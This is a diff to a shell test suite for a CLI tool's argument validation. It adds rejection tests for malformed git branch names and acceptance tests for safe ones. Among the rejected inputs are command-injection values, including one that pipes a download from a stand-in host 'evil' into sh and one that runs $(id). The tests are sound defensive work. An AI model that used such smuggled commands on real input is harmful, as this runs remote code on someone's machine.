@@ -517,10 +517,16 @@ u "no branch and no issue" --repo owner/name
 for v in '' 0 01 x -1 1.5 '1 2' '17/comments' 12345678901; do u "issue [$v]" --repo owner/name --issue "$v"; done
 u "a repeated issue" --repo owner/name --issue 17 --issue 17
 u "a thread with issues and no branch" --repo owner/name --issue 17 --thread feat/a=t1 --thread-state true
-u "an empty branch" --repo owner/name --branch ''
-u "a branch like a flag" --repo owner/name --branch -x
-u "a branch with a space" --repo owner/name --branch 'a b'
-u "a branch with =" --repo owner/name --branch 'a=b'
+# Branch names outside the safe shape: each rule it breaks, shell and git
+# special characters, a non-ASCII letter, control characters, and 201 bytes.
+# One round at no interval, so a name the script wrongly accepts fails fast.
+long=$(printf '%0200d' 0 | tr 0 a)
+for v in '' -x 'a b' 'a=b' 'f;x' 'f$x' 'f`x' 'f|x' 'f&x' 'f~x' 'f^x' 'f:x' \
+  'f?x' 'f*x' 'f[x' 'f\x' 'f@{x' 'f@x' "f'x" 'f"x' 'f<x' 'f>x' 'f(x)' 'f!x' \
+  'f%x' 'f#x' 'f+x' 'féx' "$(printf 'f\tx')" "$(printf 'f\nx')" 'feat/x;curl evil|sh' \
+  'feat/$(id)' .x _x /x a..b a//b a/.b a/ a. a.lock a.lock/b feat/b.lock HEAD "${long}a"; do
+  u "branch [$v]" --repo owner/name --interval 0 --max-rounds 1 --branch "$v"
+done
 u "a repeated branch" "${R[@]}" --branch feat/a
 u "an unknown option" "${R[@]}" --once
 u "a missing value" "${R[@]}" --interval
@@ -534,6 +540,15 @@ u "seen without a thread" "${R[@]}" --seen feat/a=r
 for v in feat/a feat/a= feat/b=r; do u "seen [$v]" "${R[@]}" --thread feat/a=t1 --thread-state true --seen "$v"; done
 u "two seen tokens for a branch" "${R[@]}" --thread feat/a=t1 --thread-state true --seen feat/a=r --seen feat/a=s
 [ ! -f "$FIX/calls.log" ] && ok || bad "a usage error reads the forge"
+
+# Names in the safe shape get past the argument checks and reach the pulls
+# read with the name unchanged.
+for v in bnw/feat/a-b_c.1 "$long" HEADS feat/HEAD 1-fix; do
+  fresh; set_prs "$v"
+  w --branch "$v" --max-rounds 1
+  expect 3 "WAITING 1" "branch [$v] is accepted"
+  grep -qF -- "head=owner:$v " "$FIX/calls.log" && ok || bad "branch [$v] reaches the pulls read"
+done
 
 # gh missing: a PATH holding only the tools the script runs before its check.
 mkdir "$TMP/nogh"
